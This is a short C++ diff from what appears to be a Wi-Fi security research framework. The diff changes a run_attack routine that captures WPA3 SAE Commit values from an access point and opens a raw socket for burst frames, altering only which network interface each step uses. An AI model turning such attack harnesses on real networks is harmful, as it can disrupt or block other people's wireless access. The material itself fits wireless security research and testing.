@@ -29,15 +29,16 @@ void run_attack(RunStatus &rs) {
 	const string variant = att_cfg.at("variant").get<string>();
 	const bool hasty = variant == "hasty_peer";
 
+	const ActorPtr gc = rs.get_actor("get_commit");
 	const optional<sae_helper::SAEPair> sae_params =
-		get_commit_values(rs, attacker.get(SK::iface), attacker.get_mon_iface(), ap.get(SK::ssid), ap.get(SK::mac), 30);
+		get_commit_values(rs, gc.get(SK::iface), attacker.get(SK::iface), ap.get(SK::ssid), ap.get(SK::mac), 30);
 	if(!sae_params.has_value()) throw run_err("SAE Commit capture failed");
 
 	const HWAddress<6> ap_mac = ap.get(SK::mac);
 	const string att_mac = attacker.get(SK::mac);
 	const size_t burst_size = att_cfg.at("burst_size").get<size_t>();
 
-	auto [fd, sock_addr] = bl0ck_attack::get_unblocking_socket(attacker.get_mon_iface());
+	auto [fd, sock_addr] = bl0ck_attack::get_unblocking_socket(attacker.get(SK::iface));
 	log(LogLevel::INFO, "SAE Commit captured, variant={}", variant);
 
 	rs.start_observers();
